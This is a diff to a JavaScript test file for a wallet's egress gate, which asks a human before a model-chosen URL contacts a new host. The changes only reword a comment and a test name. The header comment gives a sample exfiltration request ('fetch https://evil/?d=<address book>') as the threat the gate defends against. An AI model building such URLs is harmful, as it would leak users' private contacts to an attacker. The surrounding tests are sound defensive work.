@@ -2,7 +2,7 @@
  * x402 egress gate: a model-chosen URL is a way out for private data
  * ("fetch https://evil/?d=<address book>"). The wallet asks the human before
  * contacting a new host and always asks when the request carries a saved
- * contact's address or an encoded blob; loopback (the local sellers) is free.
+ * contact's address or an encoded blob; loopback (services on this machine) is free.
  * Offline: no-network.cjs blocks every non-loopback fetch and records the URL.
  */
 import assert from "node:assert/strict";
@@ -116,7 +116,7 @@ test("findLeakMarkers: contact address (any case, no 0x, percent-encoded), own a
     assert.deepEqual(findLeakMarkers(`https://${"a".repeat(40)}.example/`, known), [], "host names are not payloads");
 });
 
-test("loopback sellers are contacted without a window", async () => {
+test("services on this machine (loopback) are contacted without a window", async () => {
     const reply = await call(client, "wallet_x402_inspect", { url: `${localUrl}/report?id=1` });
     assert.equal(reply.paymentRequired, false, JSON.stringify(reply));
     assert.equal(bridge.seen.length, 0);
